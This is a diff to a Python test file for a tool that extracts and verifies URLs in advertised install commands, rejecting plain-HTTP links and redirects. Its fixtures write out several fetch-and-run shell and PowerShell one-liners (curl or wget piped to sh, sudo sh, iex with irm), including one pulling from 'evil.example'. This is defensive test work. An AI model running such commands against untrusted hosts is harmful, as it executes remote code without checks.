@@ -30,6 +30,12 @@ class VerifyAdvertisedInstallCommandsTests(unittest.TestCase):
             "curl -fsSL \\\n  https://raw.githubusercontent.com/AutomatestHQ/chaos-engine/main/install | env bash\n"
             'wget -qO- "http://evil.example/install" | /bin/sh\n'
             'Invoke-RestMethod -Uri "https://raw.githubusercontent.com/AutomatestHQ/chaos-engine/main/install.ps1" | Invoke-Expression\n'
+            'curl -fsSL "HTTPS://a.example/i.sh?x=1;y=2" | /usr/bin/env bash\n'
+            '/usr/bin/curl -fsSL https://b.example/i.sh | sudo sh\n'
+            'iex (irm https://c.example/i.ps1)\n'
+            'bash <(curl -fsSL https://d.example/i.sh)\n'
+            'sh -c "$(curl -fsSL https://e.example/i.sh)"\n'
+            "& ([scriptblock]::Create((irm https://f.example/i.ps1).Content))\n"
             "& ([scriptblock]::Create((irm https://docs.automatest.org/install))) -Scope project\n"
         )
         self.assertEqual(
@@ -39,6 +45,12 @@ class VerifyAdvertisedInstallCommandsTests(unittest.TestCase):
                 "https://raw.githubusercontent.com/AutomatestHQ/chaos-engine/main/install",
                 "http://evil.example/install",
                 "https://raw.githubusercontent.com/AutomatestHQ/chaos-engine/main/install.ps1",
+                "HTTPS://a.example/i.sh?x=1;y=2",
+                "https://b.example/i.sh",
+                "https://c.example/i.ps1",
+                "https://d.example/i.sh",
+                "https://e.example/i.sh",
+                "https://f.example/i.ps1",
                 "https://docs.automatest.org/install",
             ],
         )
@@ -81,9 +93,15 @@ class VerifyAdvertisedInstallCommandsTests(unittest.TestCase):
             self.assertIn("http downgrade", self.mod.scan_files_for_unverified_urls([md])["findings"][0]["reason"])
 
     def test_probe_rejects_non_https_and_redirect(self) -> None:
+        from unittest import mock
         self.assertFalse(self.mod.probe_live_url("http://docs.automatest.org/install")["ok"])
         with self.assertRaises(ValueError):
             self.mod._HttpsOnlyRedirect().redirect_request(None, None, 302, "Found", {}, "http://evil.example/x")  # type: ignore[arg-type]
+        with tempfile.TemporaryDirectory() as td:
+            md = Path(td) / "clean.md"
+            md.write_text("curl -fsSL https://raw.githubusercontent.com/AutomatestHQ/chaos-engine/main/install | sh\n", encoding="utf-8")
+            with mock.patch.object(self.mod, "probe_live_url", side_effect=lambda u, **_k: {"ok": False, "url": u, "problems": ["boom"]}):
+                self.assertEqual(self.mod.main(["--live-probe", str(md)]), 1)
 
 
 if __name__ == "__main__":
